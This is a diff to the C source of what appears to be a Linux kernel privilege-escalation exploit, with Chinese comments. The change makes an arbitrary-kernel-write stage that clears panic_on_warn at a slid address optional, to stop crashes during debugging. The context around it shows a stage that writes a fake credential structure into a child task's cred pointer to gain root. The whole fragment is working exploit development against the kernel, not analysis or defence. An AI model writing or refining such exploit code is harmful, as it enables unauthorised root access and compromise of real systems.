@@ -2246,12 +2246,41 @@ int main(int argc, char **argv)
          * 但漏清一个 1 就是必崩。
          */
         {
+            const char *skip = getenv("TIMER_FORCE_PANIC_STAGE");
             int pow = read_panic_on_warn();
 
-            if (pow != 0 &&
-                stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                            "panic_on_warn", raw, NULL))
-                park_forever("panic_on_warn write failed");
+            /*
+             * 默认跳过。
+             *
+             * 日志停在 `burst hit=1` 之后、`reaped` 之前 —— 也就是 payload
+             * 刚写进内核的瞬间就重启了。这次 plant 的写入目标正是
+             * panic_on_warn 的地址，所以嫌疑就在这一步。
+             *
+             * 参考实现对同一阶段的原话：「这个地址是从镜像推出来的，如果
+             * 偏了就是往内核 .data 里乱写 8 字节，观测上有几次重启正好落在
+             * 这个阶段，先关掉它做对照」—— 它自己也加了开关先关掉。
+             *
+             * 还有两个加重因素：
+             *   1. panic_on_warn 是 int（4 字节），写原语只能写 8 字节，
+             *      必然连带清掉相邻 4 字节；那里若是别的变量就是副作用。
+             *   2. pow == -1 表示读不到，不代表它是 1。为了一个不确定的
+             *      风险去写一个可能偏的地址，不划算。
+             *
+             * 设 TIMER_FORCE_PANIC_STAGE=1 才写。
+             */
+            if (!skip || strcmp(skip, "1"))
+                logf("[!] skip panic_on_warn (addr suspect; "
+                     "set TIMER_FORCE_PANIC_STAGE=1 to enable)\n");
+            else if (pow != 0 && PANIC_ON_WARN_STATIC)
+            {
+                if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
+                                "panic_on_warn", raw, NULL))
+                    logf("[!] panic_on_warn write failed, continuing\n");
+                else if (pow < 0)
+                    logf("[+] panic_on_warn zero-written (value unreadable)\n");
+                else
+                    logf("[+] panic_on_warn cleared (was %d)\n", pow);
+            }
         }
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
                         raw, &fc))
